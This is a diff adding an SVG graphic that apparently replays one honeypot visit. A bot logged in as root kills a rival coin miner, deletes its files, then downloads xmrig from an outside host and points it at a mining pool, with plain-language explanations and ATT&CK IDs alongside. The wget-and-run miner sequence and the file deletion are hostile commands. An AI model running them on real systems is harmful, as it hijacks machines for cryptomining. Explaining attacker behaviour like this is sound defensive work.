@@ -1,0 +1,34 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 900 432" role="img" aria-labelledby="t d">
+<title id="t">One visit in Room 22, replayed</title>
+<desc id="d">On the left, the commands of a test bot: it finds a fake rival coin miner, deletes it, and tries to install its own. On the right, each command in plain words.</desc>
+<style>.m{font:13px ui-monospace,SFMono-Regular,Menlo,Consolas,"DejaVu Sans Mono",monospace;white-space:pre}.s{font:15px system-ui,-apple-system,"Segoe UI",Roboto,"Noto Sans",sans-serif}.k{font-size:12.5px;fill:#8fa3b8}</style>
+<rect width="900" height="432" rx="14" fill="#10161e"/>
+<rect x="24" y="22" width="52" height="34" rx="5" fill="#e9c46a"/>
+<text x="50" y="46" text-anchor="middle" fill="#10161e" style="font:700 20px ui-monospace,Menlo,Consolas,monospace">22</text>
+<text x="92" y="45" class="s" fill="#f2f5f8">What the bot types</text>
+<text x="566" y="45" class="s" fill="#f2f5f8">What it means</text>
+<path d="M24 72H876" stroke="#253242"/>
+<rect x="528" y="84" width="8" height="324" rx="4" fill="#1d2937"/>
+<path d="M532 92V400" stroke="#6fb7c9" stroke-opacity=".55"/>
+<g class="m" fill="#8fa3b8">
+<text x="24" y="106"><tspan fill="#e9c46a"># </tspan><tspan fill="#f2f5f8">ps aux | grep -v grep | grep kdevtmpfsi</tspan></text>
+<text x="24" y="128">www-data   15596 389.0 14.6 2441336 2388200 ?        Ssl</text>
+<text x="24" y="150">  May28  59:04 /tmp/.x/kdevtmpfsi</text>
+<text x="24" y="206"><tspan fill="#e9c46a"># </tspan><tspan fill="#f2f5f8">pkill -9 kdevtmpfsi; rm -rf /tmp/.x</tspan></text>
+<text x="24" y="284"><tspan fill="#e9c46a"># </tspan><tspan fill="#f2f5f8">cd /tmp; wget -q http://203.0.113.8/xmrig -O .m;</tspan></text>
+<text x="24" y="306" fill="#f2f5f8">  chmod +x .m; ./.m -o stratum+tcp://198.51.100.7:3333</text>
+<text x="24" y="328">bash: ./.m: cannot execute binary file: Exec format error</text>
+</g>
+<g class="s" fill="#f2f5f8">
+<text x="566" y="106">Looks for coin miners. Finds the bait.</text>
+<text x="566" y="127" class="k">T1057, T1496.001</text>
+<text x="566" y="206">Stops the rival and deletes its files.</text>
+<text x="566" y="227" class="k">T1489, T1070.004</text>
+<text x="566" y="284">Downloads its own miner and starts it.</text>
+<text x="566" y="305">Nothing really runs.</text>
+<text x="566" y="326" class="k">T1105, T1222.002, T1059.004</text>
+</g>
+<path d="M24 356H510M554 356H876" stroke="#253242"/>
+<text x="24" y="388" class="s" fill="#8fa3b8">Test bot, logged in as root with "123456"</text>
+<text x="566" y="388" class="s" fill="#e9c46a">Family: Gold Digger</text>
+</svg>
